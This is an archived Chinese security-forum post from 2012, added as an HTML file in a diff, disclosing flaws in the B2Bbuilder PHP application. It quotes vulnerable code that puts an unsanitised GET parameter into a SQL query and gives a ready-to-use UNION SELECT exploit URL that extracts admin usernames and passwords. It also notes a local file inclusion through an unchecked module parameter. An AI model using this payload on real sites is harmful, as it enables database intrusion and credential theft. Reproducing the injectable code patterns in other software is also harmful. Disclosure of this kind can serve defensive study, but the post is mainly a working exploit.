@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>B2Bbuilder php SQL inj</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>B2Bbuilder php SQL inj</h1>
+
+<div class="meta">
+
+作者：kiss
+
+<br>
+
+发布时间：2012-07-07 22:37:16
+
+<br>
+
+浏览：3416
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">B2Bbuilder php SQL inj</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-07-07 22:37:16</span>
+<span class="meta_comments"><a href="articles-20489.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-122.html" title="kiss" rel="author" class="article-meta-data"><i class="fa fa-user"></i>kiss</a></span>
+                        <span class="meta_eyes">3416</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">wap/index.php<div id="code0"><pre><code class="php">if (!empty($_GET["action"]))<br>
+$action=$_GET["action"];<br>
+else<br>
+$action="home";<br>
+//$action=empty($action)?"home":$_GET["action"];<br>
+//===============================<br>
+if(in_array($action, array('home','offer_cat','offer_list','offer_detail','product_cat','product_list','product_detail','news_cat','news_list','news_detail','corporate_cat','corporate_list','corporate_detail','search','corporate_moredetail','product_showimg')))<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; require'inc/'.$action.'.php';<br>
+}</code></pre></div>news_cat.php文件<div id="code1"><pre><code class="php">if(!empty($_GET['nid']))<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $nid=$_GET['nid'];<br>
+&nbsp; &nbsp; $sql="select * from ".NEWSCAT." where pid=$nid";<br>
+&nbsp; &nbsp; $db-&gt;query($sql);<br>
+&nbsp; &nbsp; $sre=$db-&gt;getRows();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(count($sre)&gt;0)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($sre as $v)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "[资讯]&lt;a href='?action=news_list&amp;newsid=".$v['catid']."'&gt;".$v['cat']."&lt;/a&gt;&lt;br/&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo "&lt;br/&gt;&amp;nbsp;&amp;nbsp;&amp;nbsp;&amp;nbsp;&amp;nbsp;&amp;nbsp;&lt;a href='?action=news_cat'&gt;&lt;i&gt;返回&lt;/i&gt;&lt;/a&gt;&lt;br/&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //echo "&nbsp;&nbsp;&lt;anchor&gt;后退&lt;prev/&gt;&lt;/anchor&gt;&lt;br/&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; header("Location:./?action=news_list&amp;nid=".$nid);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}</code></pre></div>随便一条错误的语句即可得到数据库前缀<br>
+exp:http://site/b2b/wap/index.php?action=news_cat&amp;nid=17%20and%201=2%20uNion%20select%201,concat(0x7E217E21,user,0x3A,password,0x7E217E21),3,4,5,6,7,8%20FROM%20数据库前缀_admin<br>
+ 本地包含。受限magic_quotes_gpc<br>
+module/news/admin/newscat.php<div id="code2"><pre><code class="php">include_once("../module/".$_GET['m']."/includes/news_function.php");</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-122.html"><span>kiss</span></a><span class="posts">70篇文章</span><span class="posts">750篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
